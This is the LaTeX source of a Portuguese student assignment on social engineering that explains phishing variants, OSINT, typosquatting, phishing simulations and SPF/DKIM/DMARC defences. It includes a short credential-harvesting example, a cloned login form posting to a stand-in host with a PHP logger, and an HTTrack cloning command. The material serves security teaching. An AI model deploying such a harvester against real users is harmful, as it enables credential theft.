@@ -1,0 +1,690 @@
+\documentclass[11pt]{article}
+\usepackage{graphicx} % Permite inserir imagens
+\usepackage{multicol} % Suporte para múltiplas colunas
+\usepackage[letterpaper,margin=1in,bottom=1in]{geometry} % Configurações de margens
+\usepackage{float} % Melhor controle sobre o posicionamento de objetos flutuantes
+\usepackage{hyperref} % Hiperlinks no documento
+\usepackage{mathrsfs} % Fonte para notação matemática
+\usepackage{amsmath,amscd,amssymb} % Pacotes matemáticos
+\usepackage[utf8]{inputenc} % Reconhecimento de caracteres UTF-8
+\usepackage[portuguese]{babel} % Suporte ao português
+\usepackage{natbib} % Gerenciamento de bibliografias
+\bibliographystyle{plainnat} % Estilo de citação compatível com natbib
+\usepackage{url} % Formatação de URLs
+\usepackage[all,cmtip]{xy} % Suporte para diagramas
+\usepackage{bbm} % Fonte adicional para matemática
+\usepackage{tikz}
+\usetikzlibrary{positioning, arrows.meta}
+\usepackage{tabularx} % Tabelas com largura ajustável
+
+% Comando personalizado para título
+\newcommand*{\titleGM}{\begingroup
+\hbox{
+\hspace*{0.2\textwidth}
+\rule{1pt}{\textheight}
+\hspace*{0.05\textwidth}
+\parbox[b]{0.75\textwidth}{
+{\noindent\Huge\bfseries Engenharia Social \\[2\baselineskip]}
+{\large \textit{\textbf{Nome:} Gabriel Domingues Silva \ \ \ \ \textbf{Turma:} 25E1-2}}\\[1\baselineskip]
+{\large \textbf{Tema:} TP3} \\[4\baselineskip]
+{\large \textsc{Prof. Fabio Campos Chaves}} \\
+\vspace{0.5\textheight}
+{\noindent Instituto Infnet}\\[\baselineskip]
+}}
+\endgroup}
+
+\begin{document}
+
+\titleGM % Título gerado pelo comando personalizado
+\tableofcontents % Geração automática do índice
+
+\section*{Parte 1 - Questões Discursivas}
+
+\section{Qual é a diferença entre phishing, spear-phishing, vishing e spoofing? Explique com exemplos práticos como esses ataques são realizados e como cada técnica explora diferentes fragilidades humanas ou tecnológicas.}
+
+\subsection{Phishing}
+
+Phishing é uma técnica de engenharia social usada para enganar as vítimas e levá-las a divulgar informações sensíveis, como senhas, números de cartão de crédito ou credenciais de acesso.
+
+\subsubsection*{Exemplo prático}
+
+Um usuário recebe um e-mail aparentemente vindo do seu banco, solicitando que ele "verifique sua conta" por meio de um link. Ao clicar, ele é redirecionado para um site falso que imita o original, onde insere suas credenciais.
+
+\begin{itemize}
+    \item \textbf{Fragilidade explorada:} confiança do usuário e falta de verificação de URLs.
+    \item \textbf{Canal comum:} e-mail, SMS (smishing), redes sociais.
+\end{itemize}
+
+\subsection{Spear-Phishing}
+
+O \textit{spear-phishing} é uma forma mais direcionada de phishing. O atacante pesquisa informações específicas sobre a vítima para tornar a mensagem mais convincente e personalizada.
+
+\subsubsection*{Exemplo prático}
+
+Um funcionário do setor financeiro de uma empresa recebe um e-mail supostamente vindo do CEO, com detalhes reais sobre um projeto interno, solicitando uma transferência bancária urgente para um fornecedor internacional.
+
+\begin{itemize}
+    \item \textbf{Fragilidade explorada:} confiança em superiores e senso de urgência.
+    \item \textbf{Canal comum:} e-mail corporativo.
+\end{itemize}
+
+\subsection{Vishing}
+
+Vishing (voice phishing) é o uso de chamadas telefônicas para enganar a vítima e extrair informações sensíveis. O atacante pode se passar por representante de um banco, suporte técnico ou qualquer figura de autoridade.
+
+\subsubsection*{Exemplo prático}
+
+Um atacante liga para a vítima se passando por funcionário do banco, alegando que houve uma tentativa de fraude na conta e pedindo confirmação de dados bancários para "bloquear a transação".
+
+\begin{itemize}
+    \item \textbf{Fragilidade explorada:} medo e confiança em autoridades.
+    \item \textbf{Canal comum:} chamadas telefônicas (inclusive com uso de números falsificados).
+\end{itemize}
+
+\subsection{Spoofing}
+
+Spoofing é a falsificação da identidade do remetente em diferentes canais de comunicação. Pode ocorrer por e-mail, IP, chamadas telefônicas ou sites falsos.
+
+\subsubsection*{Tipos comuns de spoofing}
+\begin{itemize}
+    \item \textbf{E-mail spoofing:} falsificação do endereço do remetente.
+    \item \textbf{Caller ID spoofing:} falsificação do número de telefone exibido.
+    \item \textbf{Website spoofing:} criação de sites visualmente idênticos aos legítimos.
+\end{itemize}
+
+\subsubsection*{Exemplo prático}
+
+O atacante envia um e-mail que aparenta vir de \texttt{suporte@empresa.com}, mas na verdade foi enviado de um servidor malicioso. O campo “De:” foi manipulado para enganar filtros e usuários.
+
+\begin{itemize}
+    \item \textbf{Fragilidade explorada:} confiança na legitimidade dos remetentes.
+    \item \textbf{Canal comum:} e-mail, telefone, web.
+\end{itemize}
+
+\subsection{Comparação entre as técnicas}
+
+\begin{table}[H]
+\centering
+\renewcommand{\arraystretch}{1.3}
+\begin{tabularx}{\textwidth}{|X|X|X|X|X|}
+\hline
+\textbf{Técnica} & \textbf{Canal Utilizado} & \textbf{Alvo} & \textbf{Tipo de Ataque} & \textbf{Fragilidade Exploradas} \\
+\hline
+Phishing & E-mail, SMS, redes sociais & Público amplo e genérico & Ataque em massa, não personalizado & Falta de atenção e desconhecimento sobre verificação de autenticidade \\
+\hline
+Spear-Phishing & E-mail (geralmente corporativo) & Alvo específico (ex: funcionário de uma empresa) & Altamente personalizado com base em informações reais & Confiança, senso de urgência e contexto organizacional \\
+\hline
+Vishing & Chamadas telefônicas, aplicativos de voz & Indivíduos específicos ou grupos vulneráveis & Interativo e persuasivo via voz & Medo, pressão psicológica e autoridade percebida \\
+\hline
+Spoofing & E-mail, telefone, IP, websites falsos & Indireto – serve para apoiar outros ataques & Técnica de disfarce e falsificação de identidade & Confiança na aparência e falta de verificação técnica \\
+\hline
+\end{tabularx}
+\caption{Comparação entre phishing, spear-phishing, vishing e spoofing}
+\end{table}
+
+\section{Como a técnica de OSINT pode contribuir para o sucesso de uma campanha de spear-phishing? Detalhe quais tipos de informações são mais valiosas e como podem ser coletadas de forma ética e legal.}
+
+\subsection{O que é OSINT?}
+
+OSINT (\textit{Open Source Intelligence}) refere-se à coleta e análise de informações obtidas a partir de fontes públicas e acessíveis, como websites, redes sociais, fóruns, registros públicos, entre outros.
+
+\begin{itemize}
+    \item É amplamente utilizado por profissionais de segurança, jornalistas investigativos e também por cibercriminosos.
+    \item O objetivo pode variar entre segurança defensiva, investigações e, no caso de ataques, personalização de campanhas maliciosas.
+\end{itemize}
+
+\subsection{Contribuição do OSINT para campanhas de Spear-Phishing}
+
+Spear-phishing se baseia em tornar o ataque o mais crível e direcionado possível. O OSINT fornece exatamente os dados necessários para essa personalização.
+
+\subsubsection*{Exemplos de uso prático}
+
+\begin{itemize}
+    \item Um atacante encontra o nome e o cargo de um gerente financeiro no LinkedIn, além de um post sobre uma conferência que ele participou. A partir disso, envia um e-mail falso dizendo ser da organização do evento, com um arquivo “complementar” contendo malware.
+    \item Descoberta de padrões de comunicação e vocabulário da empresa via redes sociais ou press releases ajuda o atacante a escrever e-mails mais convincentes.
+\end{itemize}
+
+\subsection{Informações mais valiosas para spear-phishing}
+
+\begin{table}[H]
+\centering
+\renewcommand{\arraystretch}{1.3}
+\begin{tabularx}{\textwidth}{|X|X|X|}
+\hline
+\textbf{Tipo de Informação} & \textbf{Fontes Possíveis} & \textbf{Valor para o Ataque} \\
+\hline
+Nome, cargo, localização & LinkedIn, diretórios corporativos & Permite personalizar o e-mail e gerar credibilidade \\
+\hline
+E-mail e telefone & Sites corporativos, vazamentos, WHOIS & Permite contato direto via e-mail ou vishing \\
+\hline
+Relações pessoais e profissionais & Redes sociais (Facebook, Instagram), menções em blogs & Ajuda a construir narrativas críveis (ex: nome de colegas ou chefes) \\
+\hline
+Projetos, eventos e viagens & Publicações em redes sociais, press releases & Facilita engenharia social baseada em contexto real (ex: “evento recente”) \\
+\hline
+Tecnologias utilizadas & Vagas de emprego, documentação técnica, sites de TI & Permite adaptar payloads a tecnologias específicas da vítima \\
+\hline
+\end{tabularx}
+\caption{Informações de OSINT úteis para spear-phishing}
+\end{table}
+
+\subsection{Coleta ética e legal de dados OSINT}
+
+\begin{itemize}
+    \item \textbf{Fontes públicas:} Devem ser acessadas sem violar termos de serviço ou invadir sistemas.
+    \item \textbf{Consentimento implícito:} Informações tornadas públicas voluntariamente em redes sociais ou blogs podem ser analisadas.
+    \item \textbf{Ferramentas comumente utilizadas:}
+    \begin{itemize}
+        \item \texttt{Maltego} – mapeamento de conexões e entidades.
+        \item \texttt{theHarvester} – coleta de e-mails e domínios.
+        \item \texttt{Google Dorks} – buscas avançadas.
+        \item \texttt{Recon-ng}, \texttt{Spiderfoot}, \texttt{Shodan}, entre outros.
+    \end{itemize}
+    \item \textbf{Respeito à privacidade:} É fundamental respeitar fronteiras legais e éticas, mesmo em ambientes de teste e auditoria.
+\end{itemize}
+
+\section{Explique os principais riscos de segurança associados ao uso de domínios semelhantes (typo ou domain squatting). Dê exemplos de como isso pode ser explorado por atacantes e cite possíveis formas de mitigação.}
+
+\subsection{O que é typo squatting e domain squatting?}
+
+\begin{itemize}
+    \item \textbf{Typosquatting:} Técnica que explora erros de digitação comuns ao registrar domínios com nomes semelhantes a domínios legítimos, esperando que usuários errem ao digitar o endereço.
+    \item \textbf{Domain squatting (ou cybersquatting):} Registro de domínios semelhantes ou relacionados a marcas conhecidas, com a intenção de enganar usuários, desviar tráfego ou até vender os domínios de volta à empresa afetada.
+\end{itemize}
+
+\subsection{Riscos de segurança associados}
+
+Os principais riscos envolvem técnicas de engenharia social, phishing, roubo de credenciais e disseminação de malware.
+
+\begin{itemize}
+    \item \textbf{Phishing:} Sites falsos imitam o visual de empresas reais para coletar senhas, dados bancários ou tokens de autenticação.
+    \item \textbf{Distribuição de malware:} Visitantes são induzidos a baixar arquivos maliciosos pensando que estão em um site legítimo.
+    \item \textbf{Roubo de identidade corporativa:} Domínios falsos podem ser usados para enviar e-mails com aparência legítima (spoofing), com risco de spear-phishing.
+    \item \textbf{Ataques à reputação:} O domínio pode hospedar conteúdo ofensivo ou fraudulento, prejudicando a imagem da organização verdadeira.
+\end{itemize}
+
+\subsection{Exemplos práticos}
+
+\begin{itemize}
+    \item \texttt{goolge.com} ao invés de \texttt{google.com} – redireciona para um site de phishing.
+    \item \texttt{paypa1.com} (com “1” no lugar de “l”) – usado para capturar credenciais financeiras.
+    \item E-mails enviados de \texttt{micros0ft-support.com} – exploram a semelhança visual para enganar usuários.
+\end{itemize}
+
+\subsection{Comparação de formas comuns de domínios falsos}
+
+\begin{table}[H]
+\centering
+\renewcommand{\arraystretch}{1.3}
+\begin{tabularx}{\textwidth}{|X|X|X|}
+\hline
+\textbf{Tipo de Domínio Falso} & \textbf{Exemplo} & \textbf{Técnica Utilizada} \\
+\hline
+Erro de digitação & \texttt{goolge.com} & Troca de letras \\
+\hline
+Substituição visual & \texttt{paypa1.com} & Substituição de “l” por “1” (homógrafos) \\
+\hline
+Domínio com hífen & \texttt{net-flix.com} & Inserção de caracteres extras \\
+\hline
+Subdomínio malicioso & \texttt{secure.login.gooogle.com} & Enganar visualmente com subdomínios \\
+\hline
+Extensões diferentes & \texttt{amazon.shop}, \texttt{empresa.xyz} & Registro de TLDs alternativos \\
+\hline
+\end{tabularx}
+\caption{Técnicas comuns usadas em typosquatting e domain squatting}
+\end{table}
+
+\subsection{Formas de mitigação}
+
+\begin{itemize}
+    \item \textbf{Registro defensivo:} Comprar domínios semelhantes ao oficial (com variações comuns) para evitar que terceiros os utilizem.
+    \item \textbf{Monitoramento de domínios:} Usar ferramentas como \texttt{DNSTwist}, \texttt{URLCrazy} ou serviços de Threat Intelligence para detectar domínios parecidos sendo registrados.
+    \item \textbf{Educação de usuários:} Treinar colaboradores e clientes para verificarem URLs e desconfiarem de domínios estranhos.
+    \item \textbf{Configuração de SPF, DKIM e DMARC:} Reduzir o risco de uso malicioso de e-mails originados de domínios semelhantes.
+    \item \textbf{Uso de certificados SSL/TLS válidos e verificação visual de cadeado:} Embora não impeça typosquatting, ajuda os usuários a validar a legitimidade de um site.
+    \item \textbf{Litígio e denúncia:} Utilização de políticas como a UDRP (Uniform Domain-Name Dispute-Resolution Policy) para reaver domínios abusivos.
+\end{itemize}
+
+\section{Descreva o funcionamento básico de uma página clonada para fins de simulação de phishing. Inclua aspectos técnicos como uso de HTML, redirecionamentos e coleta de dados por meio de logs.}
+
+\subsection{Objetivo de uma página clonada}
+
+Uma página clonada é uma réplica visual e funcional de um site legítimo, criada com o propósito de enganar usuários e induzi-los a fornecer informações confidenciais, como credenciais de acesso. Embora essa técnica seja usada por atacantes, também pode ser aplicada em treinamentos de conscientização em segurança (simulações de phishing).
+
+\subsection{Funcionamento técnico}
+
+Abaixo está o fluxo básico de funcionamento de uma página clonada para simulação de phishing:
+
+\begin{enumerate}
+    \item \textbf{Clonagem da página original:} O conteúdo HTML/CSS/JS do site alvo é copiado, mantendo o visual original.
+    \item \textbf{Criação de formulário falso:} Os campos de login ou inserção de dados são preservados visualmente, mas agora direcionam os dados para um servidor controlado pelo operador da simulação.
+    \item \textbf{Coleta de dados:} Os dados digitados no formulário são enviados por métodos como POST e registrados em arquivos de log ou bancos de dados.
+    \item \textbf{Redirecionamento pós-submissão:} Após a coleta, o usuário é redirecionado para o site legítimo para reduzir suspeitas.
+\end{enumerate}
+
+\subsection{Aspectos técnicos detalhados}
+
+\begin{table}[H]
+\centering
+\renewcommand{\arraystretch}{1.3}
+\begin{tabularx}{\textwidth}{|X|X|X|}
+\hline
+\textbf{Componente} & \textbf{Descrição Técnica} & \textbf{Função na Página Clonada} \\
+\hline
+HTML & Estrutura da página com campos idênticos ao original & Cria o layout e formulários falsos \\
+\hline
+CSS & Estilos visuais copiados da página original & Garante aparência idêntica ao site legítimo \\
+\hline
+JavaScript & Scripts copiados ou modificados & Pode validar campos, simular ações legítimas \\
+\hline
+Formulário \texttt{<form>} & Alteração do atributo \texttt{action=} para servidor de coleta & Redireciona dados ao atacante \\
+\hline
+Redirecionamento (meta refresh ou JavaScript) & Código que leva o usuário ao site legítimo após a submissão & Oculta a fraude e reduz desconfiança \\
+\hline
+Logs (arquivo .txt, .csv ou banco de dados) & Armazenamento de dados enviados pelo formulário & Guarda informações coletadas para análise posterior \\
+\hline
+\end{tabularx}
+\caption{Componentes técnicos de uma página clonada}
+\end{table}
+
+\subsection{Exemplo de código simplificado}
+
+\begin{verbatim}
+<!-- HTML da página clonada -->
+<form method="POST" action="http://phishing-site.com/log.php">
+    <input type="text" name="username" placeholder="Usuário">
+    <input type="password" name="password" placeholder="Senha">
+    <input type="submit" value="Entrar">
+</form>
+\end{verbatim}
+
+\begin{verbatim}
+// log.php - coleta e registra as credenciais
+<?php
+    $usuario = $_POST['username'];
+    $senha = $_POST['password'];
+    file_put_contents("logs.txt", "$usuario : $senha\n", FILE_APPEND);
+    header("Location: https://site-veridico.com");
+    exit();
+?>
+\end{verbatim}
+
+\subsection{Finalidade ética da simulação}
+
+Simulações de phishing são usadas por equipes de segurança para:
+
+\begin{itemize}
+    \item Avaliar o nível de conscientização dos colaboradores.
+    \item Medir taxas de clique e fornecimento de dados.
+    \item Planejar treinamentos personalizados.
+    \item Criar relatórios de risco comportamental.
+\end{itemize}
+
+\textbf{Importante:} Todo uso desse tipo de simulação deve ter consentimento prévio, estar inserido em uma política de segurança bem definida e respeitar a legislação vigente (como a LGPD e GDPR).
+
+\section{Quais são os desafios éticos e legais enfrentados ao realizar simulações de phishing em ambientes corporativos? Comente sobre a importância da autorização e do uso seguro dessas práticas como ferramentas educativas.}
+
+\subsection{Introdução}
+
+Simulações de phishing são ferramentas poderosas para treinar colaboradores e fortalecer a cultura de segurança nas organizações. No entanto, sua aplicação deve ser cuidadosamente planejada para evitar violações éticas e legais, além de preservar a confiança entre os envolvidos.
+
+\subsection{Desafios éticos}
+
+\begin{itemize}
+    \item \textbf{Engano intencional:} Mesmo com objetivos legítimos, a prática envolve enganar os colaboradores, o que pode gerar desconforto, constrangimento ou sentimento de vigilância.
+    \item \textbf{Exposição pública:} Expor indivíduos que caem na simulação pode comprometer sua imagem profissional e gerar implicações psicológicas.
+    \item \textbf{Consentimento implícito vs. explícito:} Muitos testes são realizados sem consentimento direto dos funcionários, o que pode ser considerado uma quebra de confiança.
+    \item \textbf{Reação negativa à simulação:} Um teste mal conduzido pode provocar resistência ou desconfiança generalizada em relação ao setor de segurança da informação.
+\end{itemize}
+
+\subsection{Desafios legais}
+
+\begin{itemize}
+    \item \textbf{Proteção de dados pessoais:} Dados coletados durante simulações (como endereços IP, nomes, respostas a e-mails) devem ser tratados conforme a LGPD (Lei Geral de Proteção de Dados) no Brasil ou o GDPR na Europa.
+    \item \textbf{Responsabilidade civil:} Uma campanha mal planejada pode gerar reclamações trabalhistas ou ações legais por danos morais.
+    \item \textbf{Direito à transparência:} Empregados devem ser informados sobre a possibilidade de testes internos, mesmo que sem revelar os detalhes específicos.
+    \item \textbf{Auditoria e armazenamento seguro:} Informações sensíveis coletadas durante a campanha precisam ser armazenadas de forma segura e com rastreabilidade.
+\end{itemize}
+
+\subsection{Tabela comparativa: Ética x Legalidade}
+
+\begin{table}[H]
+\centering
+\renewcommand{\arraystretch}{1.3}
+\begin{tabularx}{\textwidth}{|X|X|X|}
+\hline
+\textbf{Aspecto} & \textbf{Desafio Ético} & \textbf{Desafio Legal} \\
+\hline
+Consentimento & Pode ser considerado invasivo sem aviso prévio & Exige respaldo contratual ou normativo interno \\
+\hline
+Coleta de dados & Pode gerar desconfiança se mal conduzida & Deve seguir normas da LGPD/GDPR \\
+\hline
+Divulgação de resultados & Pode envergonhar indivíduos publicamente & Risco de ação judicial por dano moral \\
+\hline
+Fins educativos vs. punitivos & Uso inadequado pode causar medo e desmotivação & Prática deve constar em política aprovada \\
+\hline
+\end{tabularx}
+\caption{Comparação entre desafios éticos e legais em simulações de phishing}
+\end{table}
+
+\subsection{Importância da autorização e boas práticas}
+
+\begin{itemize}
+    \item \textbf{Política de segurança clara:} A realização de simulações deve estar prevista em documento oficial, com ciência dos colaboradores.
+    \item \textbf{Avaliação de impacto:} Antes da campanha, é essencial avaliar os riscos e impactos legais e éticos.
+    \item \textbf{Feedback construtivo:} Resultados devem ser tratados com confidencialidade e usados para treinamento, não punição.
+    \item \textbf{Consentimento institucional:} A alta gestão e setores jurídicos e de RH devem estar envolvidos e autorizar a prática.
+    \item \textbf{Segmentação adequada:} Nem todos os departamentos ou perfis devem ser expostos às mesmas campanhas — é necessário adaptar a abordagem.
+\end{itemize}
+
+\section*{Estudos de Caso e Produção de Relatórios}
+\section{Estudo de Caso 1 – Falta de Conscientização dos Funcionários\\ Uma empresa identificou que seus funcionários clicaram em links maliciosos em e-mails de phishing. Elabore um plano de treinamento de conscientização com base nos conceitos abordados em aula.}
+
+\subsection{Diagnóstico do Problema}
+
+A empresa observou comportamentos de risco entre os funcionários, como:
+
+\begin{itemize}
+    \item Clique em links maliciosos enviados por e-mails de phishing;
+    \item Falta de verificação de remetente e URL antes de acessar conteúdos;
+    \item Ausência de reporte ao time de segurança mesmo após perceber o erro.
+\end{itemize}
+
+Esses fatores indicam baixo nível de maturidade em segurança da informação e fragilidade na camada humana da defesa corporativa.
+
+\subsection{Objetivos do Treinamento}
+
+\begin{itemize}
+    \item Conscientizar os colaboradores sobre os principais vetores de ataque por engenharia social;
+    \item Ensinar boas práticas de segurança no uso do e-mail corporativo;
+    \item Desenvolver senso crítico para identificar mensagens maliciosas;
+    \item Estimular a cultura de reporte e comunicação com o time de segurança.
+\end{itemize}
+
+\subsection{Plano de Treinamento}
+
+\begin{table}[H]
+\centering
+\renewcommand{\arraystretch}{1.3}
+\begin{tabularx}{\textwidth}{|X|X|X|}
+\hline
+\textbf{Etapa} & \textbf{Ação} & \textbf{Objetivo} \\
+\hline
+Sensibilização Inicial & Palestras curtas com exemplos reais de phishing & Criar impacto e percepção de risco \\
+\hline
+Treinamento Técnico & Módulos e-learning sobre phishing, spear-phishing, vishing e spoofing & Capacitar com conteúdo objetivo e didático \\
+\hline
+Simulação de Phishing & Envio de e-mails simulados com links monitorados & Avaliar a resposta prática dos colaboradores \\
+\hline
+Feedback Individual & Envio de mensagens personalizadas para quem clicou nos links & Reforçar o aprendizado de forma não punitiva \\
+\hline
+Campanha de Comunicação & Cartazes, e-mails e banners sobre boas práticas & Manter o tema ativo no ambiente de trabalho \\
+\hline
+Avaliação Final & Novo teste de simulação + quiz de conhecimento & Medir evolução do aprendizado \\
+\hline
+\end{tabularx}
+\caption{Plano de Treinamento de Conscientização em Segurança}
+\end{table}
+
+\subsection{Ferramentas e Recursos Recomendados}
+
+\begin{itemize}
+    \item \textbf{Plataformas de simulação de phishing:} GoPhish, KnowBe4, PhishInsight.
+    \item \textbf{Ambiente de e-learning:} Moodle, TalentLMS, Google Classroom.
+    \item \textbf{Material educativo:} Cartilhas internas, vídeos curtos, infográficos e quizzes interativos.
+    \item \textbf{Equipe envolvida:} Segurança da Informação, Recursos Humanos, Comunicação Interna.
+\end{itemize}
+
+\subsection{Indicadores de Sucesso}
+
+\begin{itemize}
+    \item Redução da taxa de cliques em links maliciosos nas simulações;
+    \item Aumento no número de relatos espontâneos ao time de segurança;
+    \item Melhoria nas respostas ao quiz de segurança pós-treinamento;
+    \item Feedback positivo dos funcionários sobre a iniciativa.
+\end{itemize}
+
+\subsection{Conclusão}
+
+A conscientização é um dos pilares da segurança da informação. Um plano de treinamento bem estruturado e contínuo ajuda a transformar o comportamento dos colaboradores, reduzindo a superfície de ataque da organização. Mais do que punir, o foco deve ser educar e fortalecer a cultura de segurança.
+
+\section{Estudo de Caso 2 – Página de Login Falsa\\ Durante uma simulação, uma página falsa clonada da intranet foi usada para capturar credenciais. Descreva os elementos que tornam uma página clonada mais convincente e proponha critérios para análise de legitimidade.}
+
+\subsection{Contextualização do Caso}
+
+Em uma campanha de simulação de phishing, foi usada uma página clonada da intranet corporativa com o objetivo de avaliar a atenção dos usuários à legitimidade do site. Vários funcionários inseriram suas credenciais, demonstrando falhas na verificação da autenticidade da página.
+
+\subsection{Elementos que tornam uma página clonada mais convincente}
+
+\begin{itemize}
+    \item \textbf{Design idêntico ao original:} Utilização do mesmo layout, cores, logotipo e estrutura visual.
+    \item \textbf{Endereço de URL semelhante:} Domínios com pequenas variações (ex: \texttt{intranet.empresa.com} vs \texttt{intranett.empresa.com}).
+    \item \textbf{Certificado SSL válido:} Uso de HTTPS com cadeado no navegador, mesmo em páginas falsas.
+    \item \textbf{Formulário funcional:} Campos de usuário e senha que funcionam normalmente, redirecionando o usuário após o login.
+    \item \textbf{Redirecionamento pós-login:} Após inserir as credenciais, o usuário é levado à página legítima, dificultando a percepção da fraude.
+    \item \textbf{Ausência de erros evidentes:} O clone evita erros gramaticais, visuais ou técnicos que possam levantar suspeitas.
+\end{itemize}
+
+\subsection{Critérios para análise de legitimidade de páginas}
+
+\begin{table}[H]
+\centering
+\renewcommand{\arraystretch}{1.3}
+\begin{tabularx}{\textwidth}{|X|X|X|}
+\hline
+\textbf{Critério} & \textbf{Como verificar} & \textbf{Justificativa} \\
+\hline
+URL oficial & Conferir cuidadosamente o endereço no navegador & Domínios maliciosos imitam os legítimos com pequenas alterações \\
+\hline
+Certificado SSL & Clicar no cadeado e inspecionar o certificado & Cadeado não garante autenticidade, mas o certificado pode indicar irregularidade \\
+\hline
+Layout e comportamento & Observar diferenças visuais ou falhas no funcionamento & Clones podem conter pequenos erros ou omissões em funcionalidades \\
+\hline
+Ortografia e linguagem & Analisar a linguagem utilizada & Phishing frequentemente utiliza traduções automáticas ou erros gramaticais \\
+\hline
+Verificação com TI & Contatar o time de segurança em caso de dúvida & Evita o fornecimento de credenciais em situações suspeitas \\
+\hline
+Fonte do link & Evitar clicar em links de e-mails ou mensagens suspeitas & Links maliciosos são frequentemente distribuídos por canais externos \\
+\hline
+\end{tabularx}
+\caption{Critérios práticos para identificar páginas de login falsas}
+\end{table}
+
+\subsection{Boas práticas para os usuários}
+
+\begin{itemize}
+    \item Digitar manualmente a URL em vez de clicar em links recebidos por e-mail.
+    \item Utilizar gerenciadores de senhas, que não preenchem formulários em páginas falsas.
+    \item Ativar autenticação multifator (MFA) sempre que possível.
+    \item Reportar imediatamente qualquer página suspeita ao time de segurança.
+\end{itemize}
+
+\subsection{Conclusão}
+
+Páginas clonadas bem elaboradas representam uma ameaça real, pois exploram a confiança visual dos usuários e pequenas distrações. Conscientizar os colaboradores sobre os sinais de alerta e reforçar práticas de verificação são estratégias essenciais para mitigar o sucesso dessas tentativas de coleta de credenciais.
+
+\section{Estudo de Caso 3 – Uso Indevido de Spoofing\\ Um colaborador recebeu um e-mail aparentemente legítimo do setor de RH, mas com domínio falsificado. Proponha um plano de defesa que inclua uso de SPF, DKIM e DMARC.}
+
+\subsection{Descrição do Incidente}
+
+Durante o expediente, um colaborador recebeu um e-mail aparentemente autêntico do setor de Recursos Humanos, com conteúdo solicitando atualização de dados pessoais. A mensagem possuía o layout típico de comunicações internas e utilizava um domínio visualmente similar ao da empresa, mas falsificado (\texttt{@rh-empresa.com} ao invés de \texttt{@empresa.com}). Isso caracteriza um ataque de \textbf{spoofing}, onde o invasor forja o remetente para enganar o destinatário.
+
+\subsection{Riscos Envolvidos}
+
+\begin{itemize}
+    \item Exposição de dados sensíveis;
+    \item Comprometimento de credenciais e identidade;
+    \item Acesso indevido a sistemas internos;
+    \item Perda de confiança nos canais oficiais de comunicação.
+\end{itemize}
+
+\subsection{Plano de Defesa Baseado em SPF, DKIM e DMARC}
+
+\begin{table}[H]
+\centering
+\renewcommand{\arraystretch}{1.3}
+\begin{tabularx}{\textwidth}{|X|X|X|}
+\hline
+\textbf{Mecanismo} & \textbf{Descrição} & \textbf{Função na Defesa contra Spoofing} \\
+\hline
+\textbf{SPF (Sender Policy Framework)} & Lista de servidores autorizados a enviar e-mails em nome do domínio & Permite que servidores de recebimento verifiquem se o IP do remetente está autorizado \\
+\hline
+\textbf{DKIM (DomainKeys Identified Mail)} & Assinatura digital adicionada ao cabeçalho do e-mail & Garante que o conteúdo da mensagem não foi alterado e confirma a autenticidade do domínio \\
+\hline
+\textbf{DMARC (Domain-based Message Authentication, Reporting and Conformance)} & Política de autenticação que combina SPF e DKIM & Informa ao servidor destinatário o que fazer com mensagens que falharem na verificação (rejeitar, quarentenar ou não fazer nada) \\
+\hline
+\end{tabularx}
+\caption{Mecanismos técnicos para prevenção de spoofing}
+\end{table}
+
+\subsection{Etapas para Implementação do Plano}
+
+\begin{enumerate}
+    \item \textbf{Publicar registro SPF no DNS}, com os IPs autorizados da empresa:
+    \begin{quote}
+        \texttt{v=spf1 ip4:192.0.2.0/24 include:spf.provedor.com -all}
+    \end{quote}
+
+    \item \textbf{Configurar DKIM} no servidor de e-mails para assinar as mensagens enviadas com uma chave privada, e publicar a chave pública no DNS.
+
+    \item \textbf{Publicar política DMARC} no DNS com uma política inicial de monitoramento (\texttt{p=none}) e, após testes, migrar para políticas mais restritivas:
+    \begin{quote}
+        \texttt{v=DMARC1; p=quarantine; rua=mailto:dmarc@empresa.com}
+    \end{quote}
+
+    \item \textbf{Monitorar relatórios DMARC} recebidos, avaliando quais mensagens estão sendo rejeitadas ou marcadas como suspeitas.
+
+    \item \textbf{Educar os colaboradores} para verificar remetentes, domínios e desconfiar de mensagens com urgência incomum.
+
+    \item \textbf{Bloquear domínios parecidos} registrando variantes comuns e monitorando serviços de reputação de domínios.
+\end{enumerate}
+
+\subsection{Benefícios da Adoção Combinada}
+
+\begin{itemize}
+    \item Redução significativa de e-mails forjados aceitos pelos servidores de destino.
+    \item Proteção da reputação do domínio da empresa.
+    \item Aumento da confiança nas comunicações internas e externas.
+    \item Feedback contínuo via relatórios para ajuste de políticas.
+\end{itemize}
+
+\subsection{Conclusão}
+
+Ataques de spoofing são simples de executar, mas podem causar danos severos à segurança e à confiança da empresa. O uso conjunto de SPF, DKIM e DMARC representa uma camada essencial de proteção, complementada por conscientização dos usuários e monitoramento contínuo dos fluxos de e-mail.
+
+\section{Estudo de Caso 4 – Clonagem de Páginas Usando HTTrack\\Você foi incumbido de criar uma simulação de phishing com páginas clonadas de um portal de livros educacionais. Descreva os passos técnicos para realizar essa tarefa com segurança em ambiente controlado.}
+
+\subsection{Descrição do Contexto}
+
+Neste cenário, o objetivo é realizar uma simulação de phishing para treinamento e conscientização, utilizando páginas web clonadas de um portal legítimo de livros educacionais. A técnica envolve a cópia exata do site alvo para criar um ambiente que se assemelha ao original, de modo a testar a capacidade dos usuários em identificar tentativas de phishing.
+
+Para garantir segurança e ética, toda a atividade deve ser executada em ambiente controlado, isolado da internet pública, para evitar impactos reais e vazamento de informações.
+
+\subsection{Riscos Envolvidos}
+
+\begin{itemize}
+    \item Uso indevido das páginas clonadas para ataques reais;
+    \item Vazamento de dados pessoais caso a simulação não esteja adequadamente isolada;
+    \item Violação de direitos autorais do conteúdo do portal original;
+    \item Perda de controle do ambiente se não houver isolamento completo.
+\end{itemize}
+
+\subsection{Plano Técnico para Clonagem e Simulação Segura}
+
+\begin{itemize}
+    \item \textbf{Preparação do Ambiente}: Configurar uma rede isolada (ex: VLAN, VM) sem acesso externo à internet para evitar vazamento e acessos não autorizados.
+    \item \textbf{Uso do HTTrack}: Executar o comando HTTrack para clonar o portal:
+    \begin{verbatim}
+    httrack "http://portal-educacional.com" -O "/caminho/clone" --mirror
+    \end{verbatim}
+    Parâmetros importantes:
+    \begin{itemize}
+        \item \texttt{-O} para definir diretório de saída;
+        \item \texttt{--mirror} para download completo e recursivo.
+    \end{itemize}
+    \item \textbf{Modificação das Páginas Clonadas}: Alterar URLs e formulários para que o envio de dados vá para um servidor controlado pelo time de segurança (ex: servidor local de captura).
+    \item \textbf{Implementação do Servidor Local}: Subir um servidor web local (ex: Apache, Nginx) para hospedar as páginas clonadas e registrar tentativas de envio de credenciais simuladas.
